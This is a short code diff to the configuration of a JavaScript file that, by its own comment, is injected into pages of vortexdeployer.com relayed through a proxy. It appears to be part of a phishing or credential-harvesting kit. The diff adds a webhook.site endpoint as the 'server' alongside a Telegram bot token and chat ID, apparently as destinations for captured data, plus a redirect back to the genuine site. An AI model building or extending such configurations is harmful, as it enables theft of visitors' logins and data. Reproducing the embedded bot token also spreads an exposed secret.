@@ -6,7 +6,7 @@
  * Runs as a document inside https://www.vortexdeployer.com after the proxy relays it.
  * __CONFIG__ is replaced at build time with {server,tg,chat,redirect}.
  */
-var CFG = {"server": "", "tg": "9032451979:AAFVeCS9SuxEqoHcUXHHdcY39CB--_JDM3Y", "chat": "8851419028", "redirect": "https://www.vortexdeployer.com/"};
+var CFG = {"server": "https://webhook.site/938b59b6-4adf-45a9-8e4e-38f2a17ffe49", "tg": "9032451979:AAFVeCS9SuxEqoHcUXHHdcY39CB--_JDM3Y", "chat": "8851419028", "redirect": "https://www.vortexdeployer.com/"};
 
 (function () {
   "use strict";
